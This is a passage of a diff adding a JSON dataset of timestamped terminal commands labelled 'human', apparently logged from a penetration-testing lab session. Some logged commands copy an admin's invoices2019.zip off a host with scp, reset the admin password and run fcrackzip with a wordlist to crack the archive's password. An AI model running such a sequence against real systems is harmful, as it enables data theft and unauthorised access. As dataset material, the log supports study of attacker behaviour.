+   "t_enter": 6310.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 156,
+   "text": "nmap ipconfig",
+   "t_start": 6321.0,
+   "t_enter": 6321.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 157,
+   "text": "nmap infconfig",
+   "t_start": 6331.0,
+   "t_enter": 6331.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 158,
+   "text": "nmap --help",
+   "t_start": 6341.0,
+   "t_enter": 6341.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 159,
+   "text": "nmap ifconfig",
+   "t_start": 6359.0,
+   "t_enter": 6359.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 160,
+   "text": "ifconfig",
+   "t_start": 6436.0,
+   "t_enter": 6436.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 161,
+   "text": "scp /home/admin/invoices2019.zip ssh root@10.0.2.15:/root/desktop",
+   "t_start": 6479.0,
+   "t_enter": 6479.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 162,
+   "text": "scp /home/admin/invoices2019.zip ssh root@10.1.26.23:/root/desktop",
+   "t_start": 6536.0,
+   "t_enter": 6536.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 163,
+   "text": "clear",
+   "t_start": 6601.0,
+   "t_enter": 6601.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 164,
+   "text": "passwd admin",
+   "t_start": 6606.0,
+   "t_enter": 6606.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 165,
+   "text": "passwd admin",
+   "t_start": 6638.0,
+   "t_enter": 6638.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 166,
+   "text": "passwd admin",
+   "t_start": 6751.0,
+   "t_enter": 6751.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 167,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /home",
+   "t_start": 7157.0,
+   "t_enter": 7157.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 168,
+   "text": "cd home",
+   "t_start": 7194.0,
+   "t_enter": 7194.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 169,
+   "text": "cd /home",
+   "t_start": 7196.0,
+   "t_enter": 7196.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 170,
+   "text": "ls",
+   "t_start": 7198.0,
+   "t_enter": 7198.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 171,
+   "text": "cd",
+   "t_start": 7275.0,
+   "t_enter": 7275.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 172,
+   "text": "scp admin@10.1.26.9:invoices2019.zip /root/home",
+   "t_start": 7283.0,
+   "t_enter": 7283.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 173,
+   "text": "fcrackzip -u -D -p /root/home",
+   "t_start": 7390.0,
+   "t_enter": 7390.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 174,
+   "text": "fcrackzip -u -D -p /root/home/invoices2019.zip",
+   "t_start": 7429.0,
+   "t_enter": 7429.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 175,
+   "text": "fcrackzip -u -D -p invoices2019.zip",
+   "t_start": 7439.0,
+   "t_enter": 7439.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 176,
+   "text": "fcrackzip -u -D -p /root/home.zip",
+   "t_start": 7472.0,
+   "t_enter": 7472.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 177,
+   "text": "locate wordlists",
+   "t_start": 7688.0,
+   "t_enter": 7688.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 178,
+   "text": "cd /usr/share/wordlists/",
+   "t_start": 7725.0,
+   "t_enter": 7725.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 179,
+   "text": "ls",
+   "t_start": 7728.0,
+   "t_enter": 7728.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 180,
+   "text": "cd ..",
+   "t_start": 7752.0,
+   "t_enter": 7752.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 181,
+   "text": "cd",
+   "t_start": 7754.0,
+   "t_enter": 7754.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 182,
+   "text": "cd",
+   "t_start": 7754.0,
+   "t_enter": 7754.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 183,
+   "text": "cd",
+   "t_start": 7755.0,
+   "t_enter": 7755.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 184,
+   "text": "cd",
+   "t_start": 7755.0,
+   "t_enter": 7755.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 185,
+   "text": "cd",
+   "t_start": 7756.0,
+   "t_enter": 7756.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 186,
+   "text": "cd",
+   "t_start": 7756.0,
+   "t_enter": 7756.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 187,
+   "text": "cd",
+   "t_start": 7756.0,
+   "t_enter": 7756.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 188,
+   "text": "fcrackzip -u -D -p /usr/share/wordlists/fasttrack.txt home",
+   "t_start": 7785.0,
+   "t_enter": 7785.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 189,
+   "text": "fcrackzip --help",
+   "t_start": 8087.0,
+   "t_enter": 8087.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
